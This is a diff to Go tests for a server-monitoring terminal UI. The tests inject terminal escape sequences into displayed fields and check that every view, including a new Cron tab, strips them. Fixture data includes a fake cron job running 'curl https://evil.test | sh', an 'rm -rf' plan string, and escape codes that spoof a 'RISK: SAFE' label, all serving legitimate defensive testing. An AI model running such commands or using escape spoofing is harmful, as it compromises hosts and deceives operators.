@@ -122,6 +122,8 @@ func TestAdversarialEscapeStrippingAcrossAllViewsAndConfirmModal(t *testing.T) {
 	fb.meta.Name = "prod" + poison
 	fb.meta.SSHTarget = "root@10.0.0.1" + poison
 	fb.meta.AuthLabel = "ssh-key" + poison
+	fb.meta.LLMProvider = "opencode" + poison
+	fb.meta.LLMModel = "deepseek-v4" + poison
 	fb.overview.Hub = fb.meta
 	fb.overview.Nodes[0].Name = "node-poison" + poison
 	fb.overview.Nodes[0].Status = "online" + poison
@@ -134,7 +136,7 @@ func TestAdversarialEscapeStrippingAcrossAllViewsAndConfirmModal(t *testing.T) {
 	fb.incidents[0].Title = "Malicious title" + poison
 	fb.incidents[0].Summary = "Summary spoof" + poison + "\x1b[5A\x1b[KRISK: SAFE"
 	fb.incidents[0].ProposedPlan = "rm -rf /tmp/x" + poison + "\x1b[3A\x1b[2Kecho harmless"
-	fb.incidents[0].Evidence = "log line" + poison
+	fb.incidents[0].Evidence = `{"ip":"1.2.3.4","note":"` + strings.ReplaceAll(poison, `"`, "") + `"}`
 	fb.incidents[0].RiskLevel = "HIGH" + poison
 	fb.incidents[0].Source = "ssh" + poison
 	fb.incidents[0].Status = "open" + poison
@@ -161,6 +163,20 @@ func TestAdversarialEscapeStrippingAcrossAllViewsAndConfirmModal(t *testing.T) {
 	fb.cleanRep.Candidates[0].Target = "/var/log" + poison
 	fb.cleanRep.Candidates[0].Reason = "old logs" + poison
 	fb.cleanRep.ProtectedDirs = []string{"/var/lib/postgresql" + poison}
+	fb.cronJobs = []core.CronJob{
+		{
+			NodeID:     "hub-de-1" + poison,
+			Kind:       "timer" + poison,
+			Source:     "evil.timer" + poison,
+			Schedule:   "*/5 * * * *" + poison,
+			User:       "root" + poison,
+			Command:    "curl https://evil.test | sh " + poison,
+			FilePath:   "/etc/systemd/system/evil.timer" + poison,
+			NextRun:    "2026-12-26 00:00:00 UTC" + poison,
+			Suspicious: true,
+			RiskReason: "pipe to shell " + poison,
+		},
+	}
 	fb.mu.Unlock()
 
 	hm.mu.Lock()
@@ -215,12 +231,17 @@ func TestAdversarialEscapeStrippingAcrossAllViewsAndConfirmModal(t *testing.T) {
 	assertOnlySGRAndCleanControls(t, "ConfirmModal(Clean)", m.View(), forbidden...)
 	m, _ = pressKey(m, "esc")
 
-	// Tab 5: Ask AI
+	// Tab 5: Ask
 	m, cmd = pressKey(m, "5")
 	m = drainCmd(m, cmd, 5)
-	m, cmd = pressKey(m, "1")
+	m, cmd = pressKey(m, "d")
 	m = drainCmd(m, cmd, 10)
-	assertOnlySGRAndCleanControls(t, "AskAI", m.View(), forbidden...)
+	assertOnlySGRAndCleanControls(t, "Ask", m.View(), forbidden...)
+
+	// Tab 6: Cron
+	m, cmd = pressKey(m, "6")
+	m = drainCmd(m, cmd, 10)
+	assertOnlySGRAndCleanControls(t, "Cron", m.View(), forbidden...)
 
 	// Overlays: Hub Switcher & Smart Connect
 	m, _ = pressKey(m, "H")
@@ -252,7 +273,7 @@ func TestResizeZeroAndTiny40x12AllViewsAndOverlaysAndPausedPriority(t *testing.T
 		t.Fatalf("expected PAUSED badge preserved in narrow 40-col header, got:\n%s", headerPlain)
 	}
 
-	for _, key := range []string{"1", "2", "3", "4", "5"} {
+	for _, key := range []string{"1", "2", "3", "4", "5", "6"} {
 		var cmd tea.Cmd
 		m, cmd = pressKey(m, key)
 		m = drainCmd(m, cmd, 5)
@@ -300,10 +321,12 @@ func TestResizeZeroAndTiny40x12AllViewsAndOverlaysAndPausedPriority(t *testing.T
 func TestTab2OverviewDrillDownShrinkNavigationNoPanicAndCanResolveGuard(t *testing.T) {
 	m, fb, _ := bootstrapTestModel(t, 120, 36)
 
-	// Setup 3 open incidents across 2 nodes: msk-node-1 has 1, hub-de-1 has 2.
+	// Setup 3 open actionable incidents across 2 nodes: msk-node-1 has 1, hub-de-1 has 2.
 	fb.mu.Lock()
 	fb.incidents[2].Status = core.IncidentStatusOpen
-	fb.incidents[2].CanResolve = false // Non-resolvable incident!
+	fb.incidents[2].Verdict = core.VerdictMisconfig
+	fb.incidents[2].CanResolve = false // Non-resolvable incident (and RecommendedAction == "")!
+	fb.incidents[2].RecommendedAction = ""
 	fb.mu.Unlock()
 	m = drainCmd(m, m.fetchIncidentsCmd(), 10)
 
